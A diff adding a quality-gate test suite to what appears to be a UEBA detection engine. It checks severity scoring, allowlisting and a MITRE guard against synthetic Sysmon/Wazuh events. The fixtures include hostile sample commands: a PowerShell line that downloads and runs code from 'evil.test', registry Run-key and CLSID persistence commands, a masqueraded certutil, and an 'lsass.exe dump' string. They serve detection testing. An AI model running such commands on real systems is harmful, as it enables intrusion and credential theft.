@@ -3479,6 +3479,425 @@ def run_priority3_checks() -> List[Tuple[str, bool, str]]:
     return checks
 
 
+def run_dynamic_generalization_checks(engine: UEBAInferenceEngine) -> List[Tuple[str, bool, str]]:
+    """Tahap A & B: Application-Agnostic Behavior Gating (Opsi A), 3-Lapis check_hard_mitre_guard(), & DG-01..DG-06."""
+    from collector.collector_wazuh import (
+        CrossOSCollector,
+        _is_benign_reg_metadata_cmd,
+        _is_browser_internal_helper,
+    )
+    from backend.inference_engine import (
+        apply_scoped_allowlist_post_eval,
+        check_hard_mitre_guard,
+    )
+    from backend.rules_registry import rules_registry
+    from backend.schemas import MatchCriteriaInput
+
+    rules_registry.load(force=True)
+    checks: List[Tuple[str, bool, str]] = []
+
+    # DG-00: Tahap A override win-new-04::andra & playbook windows_encoded_or_lolbin
+    prof_win04, src_win04 = rules_registry.resolve_default_profile("windows", "andra", agent_id="WIN-NEW-04")
+    prof_other, src_other = rules_registry.resolve_default_profile("windows", "andra", agent_id="WIN-OTHER-99")
+    pb_list = rules_registry.get_response_playbooks("windows")
+    pb_lol = next((p for p in pb_list if p.get("playbook_id") == "windows_encoded_or_lolbin"), {})
+    pb_txt = " ".join(pb_lol.get("triage_steps") or []).lower()
+    dg00_ok = (
+        prof_win04 == "Privileged_Staff"
+        and src_win04 == "config_rule"
+        and prof_other == "General_Staff"
+        and src_other == "auto_default"
+        and "%temp%" in pb_txt
+        and "originalfilename" in pb_txt
+    )
+    checks.append((
+        "DG-00_tahap_a_override_and_playbook_json",
+        dg00_ok,
+        f"win04={prof_win04}({src_win04}) other={prof_other}({src_other}) pb_temp={'%temp%' in pb_txt}",
+    ))
+
+    # DG-01: Universal Electron helper + reg.exe semantic metadata filter
+    helper_filtered = _is_browser_internal_helper(
+        "new_ide.exe",
+        '"C:\\Program Files\\NewIDE\\new_ide.exe" --type=utility --lang=en-US',
+        parent_name="new_ide.exe",
+    )
+    parent_kept = not _is_browser_internal_helper(
+        "new_ide.exe",
+        '"C:\\Program Files\\NewIDE\\new_ide.exe" --open-workspace',
+        parent_name="explorer.exe",
+    )
+    cross_child_kept = not _is_browser_internal_helper(
+        "powershell.exe",
+        'powershell.exe --type=utility -c whoami',
+        parent_name="new_ide.exe",
+    )
+    with tempfile.TemporaryDirectory() as td:
+        col = CrossOSCollector(
+            state_path=Path(td) / "s.json",
+            rules_path=ROOT_DIR / "config" / "ueba_rules.json",
+        )
+        col.ingest_line(json.dumps({
+            "timestamp": "2026-12-22T10:05:00.000+0800",
+            "agent": {"id": "099", "name": "PROD-DG-01"},
+            "rule": {"id": "67027", "level": 3},
+            "data": {"win": {
+                "system": {"eventID": "1", "channel": "Microsoft-Windows-Sysmon/Operational"},
+                "eventdata": {
+                    "user": "PROD-DG-01\\rina",
+                    "image": "C:\\Program Files\\NewIDE\\new_ide.exe",
+                    "parentImage": "C:\\Program Files\\NewIDE\\new_ide.exe",
+                    "commandLine": "\"C:\\Program Files\\NewIDE\\new_ide.exe\" --type=utility --utility-sub-type=node",
+                },
+            }},
+        }))
+        col.ingest_line(json.dumps({
+            "timestamp": "2026-12-22T10:06:00.000+0800",
+            "agent": {"id": "099", "name": "PROD-DG-01"},
+            "rule": {"id": "67027", "level": 3},
+            "data": {"win": {
+                "system": {"eventID": "1", "channel": "Microsoft-Windows-Sysmon/Operational"},
+                "eventdata": {
+                    "user": "PROD-DG-01\\rina",
+                    "image": "C:\\Windows\\System32\\reg.exe",
+                    "parentImage": "C:\\Program Files\\NewIDE\\new_ide.exe",
+                    "commandLine": "reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\NewIDE /v DisplayVersion /t REG_SZ /d 2.1.0 /f",
+                },
+            }},
+        }))
+        col.ingest_line(json.dumps({
+            "timestamp": "2026-12-22T10:07:00.000+0800",
+            "agent": {"id": "099", "name": "PROD-DG-01"},
+            "rule": {"id": "67027", "level": 3},
+            "data": {"win": {
+                "system": {"eventID": "1", "channel": "Microsoft-Windows-Sysmon/Operational"},
+                "eventdata": {
+                    "user": "PROD-DG-01\\rina",
+                    "image": "C:\\Windows\\System32\\reg.exe",
+                    "parentImage": "C:\\Users\\rina\\AppData\\Local\\Discord\\Update.exe",
+                    "commandLine": "reg.exe add HKCU\\Software\\Classes\\Discord /ve /d \"URL:Discord Protocol\" /f",
+                },
+            }},
+        }))
+        bkey = next(iter(col.open_buckets.keys()))
+        b_obj = col.build_evaluate_payload(col.open_buckets[bkey])
+        p_dict = b_obj[0]
+        res_dg01 = engine.evaluate_windows_v3_profiling(
+            features_dict=p_dict["features"],
+            profile_baseline=p_dict["profile_baseline"],
+            mitre_techniques=[],
+            forensic_evidence=p_dict["forensic_evidence"],
+        )
+        reg_neg = (
+            not _is_benign_reg_metadata_cmd("reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Evil /d x.exe /f", "app.exe")
+            and not _is_benign_reg_metadata_cmd("reg.exe add HKCU\\Software\\Classes\\CLSID\\{1234}\\InprocServer32 /ve /d x.dll /f", "app.exe")
+            and not _is_benign_reg_metadata_cmd("reg.exe add HKCU\\Software\\Classes\\Discord\\shell\\open\\command /ve /d x.exe /f", "update.exe")
+            and not _is_benign_reg_metadata_cmd("reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\X /v UninstallString /d x.exe /f", "app.exe")
+            and not _is_benign_reg_metadata_cmd("reg.exe add HKCU\\Software\\Classes\\Discord /ve /d x /f", "powershell.exe")
+        )
+        dg01_ok = (
+            helper_filtered
+            and parent_kept
+            and cross_child_kept
+            and p_dict["features"]["recon_or_admin_cmd_count"] == 0
+            and not any("--type=utility" in c for c in p_dict["forensic_evidence"]["sample_command_lines"])
+            and res_dg01["hybrid_ensemble"]["severity"] == "NORMAL"
+            and reg_neg
+        )
+        checks.append((
+            "DG-01_universal_helper_and_reg_semantic",
+            dg01_ok,
+            f"recon={p_dict['features']['recon_or_admin_cmd_count']} sev={res_dg01['hybrid_ensemble']['severity']} reg_neg={reg_neg}",
+        ))
+
+    # DG-02: %TEMP% ambigu tunggal non-LOLBin (Opsi A Behavior-Chain Gating -> NOTICE, bukan CRITICAL 95.00)
+    with tempfile.TemporaryDirectory() as td:
+        col2 = CrossOSCollector(
+            state_path=Path(td) / "s.json",
+            rules_path=ROOT_DIR / "config" / "ueba_rules.json",
+        )
+        col2.ingest_line(json.dumps({
+            "timestamp": "2026-12-22T02:10:00.000+0800",
+            "agent": {"id": "099", "name": "WIN-NEW-04"},
+            "rule": {"id": "67027", "level": 3},
+            "data": {"win": {
+                "system": {"eventID": "1", "channel": "Microsoft-Windows-Sysmon/Operational"},
+                "eventdata": {
+                    "user": "WIN-NEW-04\\andra",
+                    "image": "C:\\Users\\andra\\AppData\\Local\\Temp\\vendor_upd\\upd.exe",
+                    "parentImage": "C:\\Program Files\\Vendor\\app.exe",
+                    "originalFileName": "upd.exe",
+                    "hashes": "SHA256=" + "A" * 64,
+                    "commandLine": "\"C:\\Users\\andra\\AppData\\Local\\Temp\\vendor_upd\\upd.exe\" --check",
+                },
+            }},
+        }))
+        bkey2 = next(iter(col2.open_buckets.keys()))
+        p2, _ = col2.build_evaluate_payload(col2.open_buckets[bkey2])
+        p2["features"]["off_hours_events"] = 10
+        p2["features"]["total_events"] = 20
+        m2 = map_forensic_to_mitre(p2["forensic_evidence"], p2["features"], "", os_type="windows")
+        r2 = engine.evaluate_windows_v3_profiling(
+            features_dict=p2["features"],
+            profile_baseline="Privileged_Staff",
+            mitre_techniques=m2,
+            forensic_evidence=p2["forensic_evidence"],
+        )
+        s2 = float(r2["hybrid_ensemble"]["combined_risk_score"])
+        dg02_ok = (
+            p2["forensic_evidence"]["hard_evasion_lolbin_count"] == 0
+            and p2["forensic_evidence"]["ambiguous_temp_exec_count"] == 1
+            and "upd.exe" in p2["forensic_evidence"]["observed_original_filenames"]
+            and any(h.startswith("SHA256=") for h in p2["forensic_evidence"]["observed_file_hashes"])
+            and 65.0 <= s2 < 78.5
+            and r2["hybrid_ensemble"]["severity"] == "NOTICE"
+        )
+        checks.append((
+            "DG-02_temp_ambiguous_single_notice_gate",
+            dg02_ok,
+            f"score={s2:.2f} sev={r2['hybrid_ensemble']['severity']} hard_ev={p2['forensic_evidence']['hard_evasion_lolbin_count']} ambig={p2['forensic_evidence']['ambiguous_temp_exec_count']}",
+        ))
+
+    # DG-03: Anti-Masquerading LOLBin (helper.exe dengan OriginalFileName=certutil.exe di %TEMP%)
+    with tempfile.TemporaryDirectory() as td:
+        col3 = CrossOSCollector(
+            state_path=Path(td) / "s.json",
+            rules_path=ROOT_DIR / "config" / "ueba_rules.json",
+        )
+        col3.ingest_line(json.dumps({
+            "timestamp": "2026-12-22T10:15:00.000+0800",
+            "agent": {"id": "099", "name": "WIN-NEW-04"},
+            "rule": {"id": "67027", "level": 3},
+            "data": {"win": {
+                "system": {"eventID": "1", "channel": "Microsoft-Windows-Sysmon/Operational"},
+                "eventdata": {
+                    "user": "WIN-NEW-04\\andra",
+                    "image": "C:\\Users\\andra\\AppData\\Local\\Temp\\drop\\helper.exe",
+                    "parentImage": "C:\\Windows\\System32\\cmd.exe",
+                    "originalFileName": "certutil.exe",
+                    "commandLine": "\"C:\\Users\\andra\\AppData\\Local\\Temp\\drop\\helper.exe\" -encode a.txt b.txt",
+                },
+            }},
+        }))
+        bkey3 = next(iter(col3.open_buckets.keys()))
+        p3, _ = col3.build_evaluate_payload(col3.open_buckets[bkey3])
+        m3 = map_forensic_to_mitre(p3["forensic_evidence"], p3["features"], "", os_type="windows")
+        r3 = engine.evaluate_windows_v3_profiling(
+            features_dict=p3["features"],
+            profile_baseline="Privileged_Staff",
+            mitre_techniques=m3,
+            forensic_evidence=p3["forensic_evidence"],
+        )
+        blk3, rsn3 = check_hard_mitre_guard(m3, p3["forensic_evidence"], p3["features"], os_type="windows")
+        dg03_ok = (
+            p3["forensic_evidence"]["hard_evasion_lolbin_count"] >= 1
+            and r3["hybrid_ensemble"]["severity"] in {"WARNING", "CRITICAL"}
+            and blk3 is True
+            and any("MASQUERADED_LOLBIN" in x or "EVASION_LOLBIN" in x for x in rsn3)
+        )
+        checks.append((
+            "DG-03_anti_masquerading_lolbin_originalfilename",
+            dg03_ok,
+            f"sev={r3['hybrid_ensemble']['severity']} hard_ev={p3['forensic_evidence']['hard_evasion_lolbin_count']} blocked={blk3} reasons={rsn3[:3]}",
+        ))
+
+    # DG-04: Multi-Signal Kill-Chain (%TEMP% + Restricted SACL 4663 -> CRITICAL & blocked)
+    f4 = {
+        "total_events": 15, "logon_count": 1, "privileged_logon_count": 0, "failed_logon_count": 0,
+        "off_hours_events": 0, "is_weekend": 0, "avg_hour": 10.0, "unique_processes": 4,
+        "process_diversity": 0.27, "unique_targets": 2, "recon_or_admin_cmd_count": 0,
+        "object_access_denied_count": 1, "archive_or_nonbrowser_net_count": 0, "admin_cmd_ratio": 0.0,
+        "remote_or_explicit_logon_count": 0, "persistence_or_account_mod_count": 0,
+        "encoded_or_lolbin_count": 1, "unseen_process_count": 1,
+    }
+    fe4 = {
+        "sample_command_lines": [
+            "C:\\Users\\andra\\AppData\\Local\\Temp\\x\\tool.exe",
+            "EID 4663 AccessDenied C:\\UEBA-Lab\\Restricted\\payroll.csv",
+        ],
+        "triggered_wazuh_rules": ["67027"],
+        "observed_processes": ["tool.exe"],
+        "observed_targets": ["C:\\UEBA-Lab\\Restricted\\payroll.csv"],
+        "hard_evasion_lolbin_count": 0,
+        "ambiguous_temp_exec_count": 1,
+    }
+    m4 = map_forensic_to_mitre(fe4, f4, "", os_type="windows")
+    r4 = engine.evaluate_windows_v3_profiling(
+        features_dict=f4, profile_baseline="General_Staff",
+        mitre_techniques=m4, forensic_evidence=fe4,
+    )
+    blk4, _ = check_hard_mitre_guard(m4, fe4, f4, os_type="windows")
+    dg04_ok = (
+        r4["hybrid_ensemble"]["severity"] == "CRITICAL"
+        and r4["hybrid_ensemble"]["combined_risk_score"] >= 91.2
+        and blk4 is True
+    )
+    checks.append((
+        "DG-04_temp_plus_crown_jewel_kill_chain",
+        dg04_ok,
+        f"score={r4['hybrid_ensemble']['combined_risk_score']:.2f} sev={r4['hybrid_ensemble']['severity']} blocked={blk4}",
+    ))
+
+    # DG-05: 2-Tier T1059.001 & Lapis 1 check_hard_mitre_guard()
+    f5 = {
+        "total_events": 12, "logon_count": 1, "privileged_logon_count": 1, "failed_logon_count": 0,
+        "off_hours_events": 2, "is_weekend": 0, "avg_hour": 14.0, "unique_processes": 3,
+        "process_diversity": 0.25, "unique_targets": 1, "recon_or_admin_cmd_count": 1,
+        "object_access_denied_count": 0, "archive_or_nonbrowser_net_count": 0, "admin_cmd_ratio": 0.0833,
+        "remote_or_explicit_logon_count": 0, "persistence_or_account_mod_count": 0,
+        "encoded_or_lolbin_count": 0, "unseen_process_count": 0,
+    }
+    fe5_t2 = {
+        "sample_command_lines": [
+            "powershell.exe -ExecutionPolicy Bypass -File C:\\Users\\ANDRA\\.gemini\\antigravity\\brain\\run.ps1"
+        ],
+        "triggered_wazuh_rules": ["67027"],
+        "observed_processes": ["powershell.exe"],
+        "observed_targets": ["C:\\Users\\ANDRA\\.gemini\\antigravity\\brain\\run.ps1"],
+        "parent_child_pairs": ["antigravity.exe->powershell.exe"],
+        "observed_original_filenames": ["powershell.exe"],
+        "hard_evasion_lolbin_count": 0,
+        "ambiguous_temp_exec_count": 0,
+    }
+    m5_t2 = map_forensic_to_mitre(fe5_t2, f5, "", os_type="windows")
+    blk5_t2, rsn5_t2 = check_hard_mitre_guard(m5_t2, fe5_t2, f5, os_type="windows")
+    r5_t2 = engine.evaluate_windows_v3_profiling(
+        features_dict=f5, profile_baseline="Privileged_Staff",
+        mitre_techniques=m5_t2, forensic_evidence=fe5_t2,
+    )
+    hook5 = apply_scoped_allowlist_post_eval(
+        r5_t2,
+        {
+            "agent_id": "WIN-NEW-04", "user_id": "andra", "profile_baseline": "Privileged_Staff",
+            "os_type": "windows", "window_start": "2026-12-22T14:00:00+08:00",
+            "mitre_techniques": m5_t2, "forensic_evidence": fe5_t2, "features": f5,
+        },
+        [{
+            "rule_id": "al-dg05", "agent_id": "WIN-NEW-04", "user_id": "andra",
+            "rule_scope": "entity_only", "is_active": True,
+            "match_criteria": {
+                "agent_id": "WIN-NEW-04", "user_id": "andra",
+                "parent_process": "antigravity.exe", "process_name": "powershell.exe",
+                "target_path_prefix": "C:\\Users\\ANDRA\\.gemini\\antigravity\\",
+            },
+        }],
+    )
+    # Tier-1 attack dalam jendela yang sama wajib menang & diblokir
+    fe5_t1 = dict(fe5_t2, sample_command_lines=[
+        fe5_t2["sample_command_lines"][0],
+        "powershell.exe -ExecutionPolicy Bypass -File C:\\Users\\ANDRA\\.gemini\\antigravity\\brain\\run.ps1; Invoke-Expression (New-Object Net.WebClient).DownloadString('http://evil.test/x')",
+    ])
+    m5_t1 = map_forensic_to_mitre(fe5_t1, f5, "", os_type="windows")
+    blk5_t1, _ = check_hard_mitre_guard(m5_t1, fe5_t1, f5, os_type="windows")
+    t1_entry = next((m for m in m5_t1 if m["technique_id"] == "T1059.001"), {})
+    dg05_ok = (
+        any(m["technique_id"] == "T1059.001" and m.get("guard_tier") == "context_sensitive" for m in m5_t2)
+        and blk5_t2 is False
+        and hook5["matched"] is True
+        and hook5["result"]["hybrid_ensemble"]["severity"] == "NORMAL"
+        and "ALLOWLIST_LEARNED" in hook5["result"]["hybrid_ensemble"]["detection_source"]
+        and t1_entry.get("guard_tier") == "hard"
+        and blk5_t1 is True
+    )
+    checks.append((
+        "DG-05_2tier_t1059_001_guard_lapis1",
+        dg05_ok,
+        f"t2_blk={blk5_t2}({rsn5_t2}) hook={hook5['matched']} t1_tier={t1_entry.get('guard_tier')} t1_blk={blk5_t1}",
+    ))
+
+    # DG-06: %TEMP% ambigu Approve & Learn + Lapis 2 & 3 Guard (Tolak wildcard/root/<4attr/Users\Public/cred)
+    f6 = {
+        "total_events": 25, "logon_count": 0, "privileged_logon_count": 0, "failed_logon_count": 0,
+        "off_hours_events": 10, "is_weekend": 0, "avg_hour": 2.0, "unique_processes": 3,
+        "process_diversity": 0.12, "unique_targets": 1, "recon_or_admin_cmd_count": 0,
+        "object_access_denied_count": 0, "archive_or_nonbrowser_net_count": 0, "admin_cmd_ratio": 0.0,
+        "remote_or_explicit_logon_count": 0, "persistence_or_account_mod_count": 0,
+        "encoded_or_lolbin_count": 2, "unseen_process_count": 1,
+    }
+    fe6_ok = {
+        "sample_command_lines": ["C:\\Users\\andra\\AppData\\Local\\Temp\\exebox-escape-abc\\exeboxtools\\gdrive.exe --version"],
+        "triggered_wazuh_rules": ["67027"],
+        "observed_processes": ["gdrive.exe"],
+        "observed_targets": ["C:\\Users\\andra\\AppData\\Local\\Temp\\exebox-escape-abc\\exeboxtools\\gdrive.exe"],
+        "parent_child_pairs": ["antigravity.exe->gdrive.exe"],
+        "observed_original_filenames": ["gdrive.exe"],
+        "hard_evasion_lolbin_count": 0,
+        "ambiguous_temp_exec_count": 2,
+    }
+    blk6_ok, _ = check_hard_mitre_guard([], fe6_ok, f6, os_type="windows")
+    r6 = engine.evaluate_windows_v3_profiling(
+        features_dict=f6, profile_baseline="Privileged_Staff",
+        mitre_techniques=[], forensic_evidence=fe6_ok,
+    )
+    hook6 = apply_scoped_allowlist_post_eval(
+        r6,
+        {
+            "agent_id": "WIN-NEW-04", "user_id": "andra", "profile_baseline": "Privileged_Staff",
+            "os_type": "windows", "window_start": "2026-12-22T02:00:00+08:00",
+            "mitre_techniques": [], "forensic_evidence": fe6_ok, "features": f6,
+        },
+        [{
+            "rule_id": "al-dg06", "agent_id": "WIN-NEW-04", "user_id": "andra",
+            "rule_scope": "entity_only", "is_active": True,
+            "match_criteria": {
+                "agent_id": "WIN-NEW-04", "user_id": "andra",
+                "parent_process": "antigravity.exe", "process_name": "gdrive.exe",
+                "target_path_prefix": "C:\\Users\\andra\\AppData\\Local\\Temp\\exebox-escape-abc\\",
+            },
+        }],
+    )
+    # Cek validasi Pydantic anti-wildcard & minimal 4 atribut untuk subfolder \AppData\Local\Temp\
+    crit_valid_4 = True
+    try:
+        MatchCriteriaInput(
+            agent_id="WIN-NEW-04", user_id="andra", parent_process="antigravity.exe",
+            target_path_prefix="C:\\Users\\andra\\AppData\\Local\\Temp\\exebox-escape-abc\\",
+        )
+    except Exception:
+        crit_valid_4 = False
+    crit_reject_wc = False
+    try:
+        MatchCriteriaInput(
+            agent_id="WIN-NEW-04", user_id="andra", parent_process="antigravity.exe",
+            target_path_prefix="C:\\Users\\andra\\AppData\\Local\\Temp\\*",
+        )
+    except Exception:
+        crit_reject_wc = True
+    crit_reject_root = False
+    try:
+        MatchCriteriaInput(
+            agent_id="WIN-NEW-04", user_id="andra", parent_process="antigravity.exe",
+            target_path_prefix="C:\\Users\\andra\\AppData\\Local\\Temp\\",
+        )
+    except Exception:
+        crit_reject_root = True
+    crit_reject_3attr = False
+    try:
+        MatchCriteriaInput(
+            agent_id="WIN-NEW-04", user_id="andra",
+            target_path_prefix="C:\\Users\\andra\\AppData\\Local\\Temp\\exebox-escape-abc\\",
+        )
+    except Exception:
+        crit_reject_3attr = True
+    blk6_pub, _ = check_hard_mitre_guard([], dict(fe6_ok, observed_targets=["C:\\Users\\Public\\x.exe"]), f6, os_type="windows")
+    blk6_shm, _ = check_hard_mitre_guard([], dict(fe6_ok, observed_targets=["/dev/shm/x"]), f6, os_type="windows")
+    blk6_cred, _ = check_hard_mitre_guard([], dict(fe6_ok, sample_command_lines=["lsass.exe dump"]), f6, os_type="windows")
+    dg06_ok = (
+        blk6_ok is False
+        and hook6["matched"] is True
+        and hook6["result"]["hybrid_ensemble"]["severity"] == "NORMAL"
+        and crit_valid_4 and crit_reject_wc and crit_reject_root and crit_reject_3attr
+        and blk6_pub is True and blk6_shm is True and blk6_cred is True
+    )
+    checks.append((
+        "DG-06_temp_approve_learn_guard_lapis2_3",
+        dg06_ok,
+        f"ok_blk={blk6_ok} hook={hook6['matched']} v4={crit_valid_4} wc={crit_reject_wc} root={crit_reject_root} lt4={crit_reject_3attr} pub={blk6_pub} shm={blk6_shm} cred={blk6_cred}",
+    ))
+
+    return checks
+
+
 def main() -> int:
     engine = UEBAInferenceEngine()
     engine.load()
@@ -3495,6 +3914,7 @@ def main() -> int:
     suite_d_checks = run_approve_learn_suite_d_checks(engine)
     stage4b_checks = run_stage4b_maturity_drift_and_ui_checks(engine)
     p3_checks = run_priority3_checks()
+    dg_checks = run_dynamic_generalization_checks(engine)
 
     print("=== [1] SYNTAX & CONFIG INTEGRITY ===")
     for name, ok, detail in cfg_checks:
@@ -3539,6 +3959,7 @@ def main() -> int:
     suite_d_ok = all(ok for _, ok, _ in suite_d_checks)
     stage4b_ok = all(ok for _, ok, _ in stage4b_checks)
     p3_ok = all(ok for _, ok, _ in p3_checks)
+    dg_ok = all(ok for _, ok, _ in dg_checks)
 
     print("\n=== [5] WINDOWS UNAUTHENTICATED 4625 BUCKETING ===")
     for name, ok, detail in unauth_checks:
@@ -3572,6 +3993,10 @@ def main() -> int:
     for name, ok, detail in p3_checks:
         print(f"  [{'PASS' if ok else 'FAIL'}] {name}: {detail}")
 
+    print("\n=== [13] GENERALISASI DINAMIS (TAHAP A & B — DG-00 s/d DG-06) ===")
+    for name, ok, detail in dg_checks:
+        print(f"  [{'PASS' if ok else 'FAIL'}] {name}: {detail}")
+
     fpr_pct = (fp_fails / len(suite_a)) * 100.0
     tpr_pct = (tp_passes / len(suite_b)) * 100.0
     print("\n=== QUALITY GATE SUMMARY ===")
@@ -3587,7 +4012,8 @@ def main() -> int:
         f"Dataset Export ML = {'PASS' if export_ok else 'FAIL'} | "
         f"Approve & Learn Suite D = {'PASS' if suite_d_ok else 'FAIL'} | "
         f"Stage 4B Mature/Drift/UI = {'PASS' if stage4b_ok else 'FAIL'} | "
-        f"Prioritas 3 = {'PASS' if p3_ok else 'FAIL'}"
+        f"Prioritas 3 = {'PASS' if p3_ok else 'FAIL'} | "
+        f"Dynamic Gen (DG) = {'PASS' if dg_ok else 'FAIL'}"
     )
 
     overall_ok = (
@@ -3603,6 +4029,7 @@ def main() -> int:
         and suite_d_ok
         and stage4b_ok
         and p3_ok
+        and dg_ok
     )
     return 0 if overall_ok else 1
 
